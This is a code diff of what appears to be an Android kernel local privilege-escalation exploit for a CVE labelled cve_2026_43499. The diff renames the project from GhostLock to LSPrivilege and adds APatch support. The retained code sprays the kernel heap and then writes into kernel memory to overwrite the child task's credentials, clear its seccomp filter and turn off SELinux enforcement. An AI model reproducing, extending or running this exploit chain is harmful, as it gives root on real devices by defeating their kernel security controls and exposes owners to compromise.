@@ -1,5 +1,5 @@
 /*
- * GhostLock — cve_2026_43499 backend procedure (Batch 4, D1=B).
+ * LSPrivilege — cve_2026_43499 backend procedure (Batch 4, D1=B).
  *
  * The setup stage, the W1-W3 step sequence and the shared write/retry
  * primitives moved out of the retired ExploitProcedure. The middleware policy
@@ -9,20 +9,30 @@
  * order, same log text.
  */
 
+#ifndef _GNU_SOURCE
+#define _GNU_SOURCE
+#endif
+
 #include "session/backend/cve_2026_43499_backend.hpp"
 
 #include "attack/ops.hpp"
-#include "common.h"
+#include "attack/startup_diagnostics.hpp"
+#include "kernel/runtime_struct_offsets.h"
 #include "kernel/target.h"
 #include "kernelsnitch/utils.h"
+#include "memory/kernel_page_preparer.hpp"
+#include "memory/payload_page_pool.hpp"
 #include "profile/macros.h"
+#include "race/thread_ops.hpp"
 #include "race/threads.hpp"
 #include "route/route_api.hpp"
 #include "route/route_middleware.hpp"
 #include "route/route_policy.hpp"
+#include "session/exploit_session.hpp"
 #include "session/handoff_probe.hpp"
+#include "session/root_preflight.hpp"
+#include "session/runtime_config.h"
 #include "session/victim_process.hpp"
-#include "support/decls.hpp"
 #include "support/fatal_error.hpp"
 #include "support/run_state.hpp"
 
@@ -32,9 +42,10 @@
 #include <cstdint>
 #include <optional>
 #include <string_view>
+#include <sys/wait.h>
 #include <utility>
 
-namespace ghostlock::session::backend {
+namespace lsprivilege::session::backend {
     namespace {
         /* Shared write/retry sequence. */
         template <class M>
@@ -74,7 +85,7 @@ namespace ghostlock::session::backend {
                 }
                 Status routed = Cve2026_43499Policy::template attack_write<M>(session, request, stage);
                 if (!routed) {
-                    support::discard_prebuilt_page();
+                    memory::discard_prebuilt_page();
                     pr_warning("%s attempt %u route failed; backing off\n", stage, attempt);
                     usleep(100000);
                     continue;
@@ -168,7 +179,7 @@ namespace ghostlock::session::backend {
                 if (vr_needed < 0) {
                     vr_needed = 1; /* /proc/modules unreadable: assume loaded */
                     if (FILE *m = fopen("/proc/modules", "r")) {
-                        auto close_modules = ghostlock::support::make_scope_exit(
+                        auto close_modules = lsprivilege::support::make_scope_exit(
                             [m]() noexcept { fclose(m); });
                         std::array<char, 256> mod{};
                         vr_needed = 0;
@@ -218,7 +229,7 @@ namespace ghostlock::session::backend {
 
             support::run_state::enter("w2a");
             Status got_root = retry_write_stage<M>(
-                session, "W2: cred", child_task + ghostlock::profile::task_cred_off(), 2,
+                session, "W2: cred", child_task + lsprivilege::profile::task_cred_off(), 2,
                 g_exploit_session.profile.w2_attempts(),
                 g_exploit_session.profile.w2_settle_us(),
                 victim::verify_w2_stage, &w2_context, 0);
@@ -268,7 +279,7 @@ namespace ghostlock::session::backend {
             if (!exact_target) {
                 support::run_state::enter("w3a");
                 Status dir_ok = retry_write_stage<M>(
-                    session, "W3-0: leaf dir", child_task + ghostlock::profile::task_comm_off(), 1, 4, 50000,
+                    session, "W3-0: leaf dir", child_task + lsprivilege::profile::task_comm_off(), 1, 4, 50000,
                     victim::verify_leaf_dir_stage, &w3_context, 1);
                 if (!dir_ok) {
                     /* U01/S14: upstream retires the child instead of guessing the leaf
@@ -287,8 +298,8 @@ namespace ghostlock::session::backend {
                                          ? child_task - 8
                                          : child_task + kernel::TASK_THREAD_INFO_FLAGS_OFF;
             uintptr_t mode_target = w3_context.leaf_to_target8
-                                        ? child_task + ghostlock::profile::task_seccomp_off() - 8
-                                        : child_task + ghostlock::profile::task_seccomp_off();
+                                        ? child_task + lsprivilege::profile::task_seccomp_off() - 8
+                                        : child_task + lsprivilege::profile::task_seccomp_off();
 
             uint32_t w3_attempts = g_exploit_session.profile.w3_attempts();
             for (uint32_t attempt = 1; attempt <= w3_attempts; attempt++) {
@@ -331,7 +342,8 @@ namespace ghostlock::session::backend {
             }
 
             if (!seccomp_ok) {
-                pr_warning("W3 seccomp clear failed; ksud late-load will likely stay blocked\n");
+                pr_warning("W3 seccomp clear failed; %s late-load will likely stay blocked\n",
+                           config::runtime_config_snapshot().is_apatch() ? "apd" : "ksud");
                 return false;
             }
             pr_success("child seccomp fully bypassed (forked workers run filter-free)\n");
@@ -349,7 +361,7 @@ namespace ghostlock::session::backend {
                 const profile::MulticastWaiterLayout mcast = session.profile.multicast_layout();
                 const uintptr_t w1_scratch_poison =
                         (session.heap.current.base) + mcast.buffer_size.value_or(0);
-                if (!support::quarantine_reclaim_sockets()) {
+                if (!memory::quarantine_reclaim_sockets()) {
                     pr_warning("W1 scratch page quarantine failed\n");
                     return false;
                 }
@@ -370,7 +382,7 @@ namespace ghostlock::session::backend {
                 }
                 if (repaired) {
                     pr_success("private scratch repaired; releasing quarantine\n");
-                    support::release_quarantined_reclaim_sockets();
+                    memory::release_quarantined_reclaim_sockets();
                     return true;
                 }
                 pr_warning("private scratch repair failed; keeping page quarantined\n");
@@ -398,7 +410,7 @@ namespace ghostlock::session::backend {
                 selinux_ok = retry_write_stage<M>(
                     session,
                     "W1: SELinux",
-                    session.addresses.data_alias(ghostlock::profile::selinux_enforcing()),
+                    session.addresses.data_alias(lsprivilege::profile::selinux_enforcing()),
                     1, w1_attempts,
                     g_exploit_session.profile.w1_settle_us(),
                     victim::verify_selinux_stage, nullptr, 0);
@@ -426,7 +438,7 @@ namespace ghostlock::session::backend {
                                                const profile::kernel_offsets &decoded,
                                                const char *debug_dir, bool force_attack) {
         session.heap.init();
-        support::disable_rseq_for_thread();
+        race::disable_rseq_for_thread();
         kernel::set_unbuffer();
         signal(SIGPIPE, SIG_IGN);
         kernel::set_limit();
@@ -445,16 +457,17 @@ namespace ghostlock::session::backend {
          * cold boot clears the module for a real run. The forced test skips
          * this check on purpose and relies on the root script discarding the
          * child. */
-        if (!force_attack && ksu_root_owned()) {
-            pr_warning("KernelSU already has root; skipping exploit "
-                "(cold boot for a clean run, or enable the forced test)\n");
+        if (should_skip_rooted_attack(force_attack)) {
+            pr_warning("%s already has root; skipping exploit "
+                "(cold boot for a clean run, or enable the forced test)\n",
+                config::runtime_config_snapshot().is_apatch() ? "APatch" : "KernelSU");
             return StageResult::Done;
         }
         attack::write_root_script();
 
         attack::apply_iomem_cache();
-        support::log_startup_context();
-        support::init_p0_profile();
+        attack::log_startup_context();
+        attack::init_p0_profile();
         kernel::pin_to_core(static_cast<size_t>(config::runtime_config_snapshot().main_cpu));
         pr_info("main thread running on cpu=%d\n", sched_getcpu());
 
@@ -481,7 +494,7 @@ namespace ghostlock::session::backend {
          * relink: waiter words are {pc = value, right = 0, left = target} and
          * the node is RED so no color fixup runs. leaf=1 is the value=0 payload. */
         attack::timer_mark("  heap spray start");
-        (session.heap.current.base) = support::prepare_good_kernel_page(request);
+        (session.heap.current.base) = memory::prepare_good_kernel_page(request);
         if (!(session.heap.current.base)) {
             pr_warning("  heap spray failed\n");
             return 0;
@@ -508,6 +521,9 @@ namespace ghostlock::session::backend {
                 return StageResult::Failed;
             case StageResult::Done:
                 return StageResult::Done;
+            case StageResult::CleanSkip:
+            case StageResult::CleanFailure:
+                return StageResult::Failed;
             case StageResult::Continue:
                 break;
         }
@@ -516,6 +532,9 @@ namespace ghostlock::session::backend {
                 return StageResult::Failed;
             case StageResult::Done:
                 return StageResult::Done;
+            case StageResult::CleanSkip:
+            case StageResult::CleanFailure:
+                return StageResult::Failed;
             case StageResult::Continue:
                 break;
         }
@@ -536,8 +555,9 @@ namespace ghostlock::session::backend {
             if (w3<M>(session, chain, w2_context, child_task)) break;
         }
         if (!chain.seccomp_ok) {
-            pr_warning("W3 seccomp bypass failed after %u chain rounds; ksud late-load will likely stay blocked\n",
-                       chain_rounds);
+            pr_warning("W3 seccomp bypass failed after %u chain rounds; %s late-load will likely stay blocked\n",
+                       chain_rounds,
+                       config::runtime_config_snapshot().is_apatch() ? "apd" : "ksud");
         }
         /* The frontend handoff step finishes the run. */
         return StageResult::Continue;
@@ -558,4 +578,4 @@ namespace ghostlock::session::backend {
         ExploitSession &, const memory::WriteRequest &, const char *);
     template Status Cve2026_43499Policy::attack_write<route::MulticastPolicy>(
         ExploitSession &, const memory::WriteRequest &, const char *);
-} // namespace ghostlock::session::backend
+} // namespace lsprivilege::session::backend
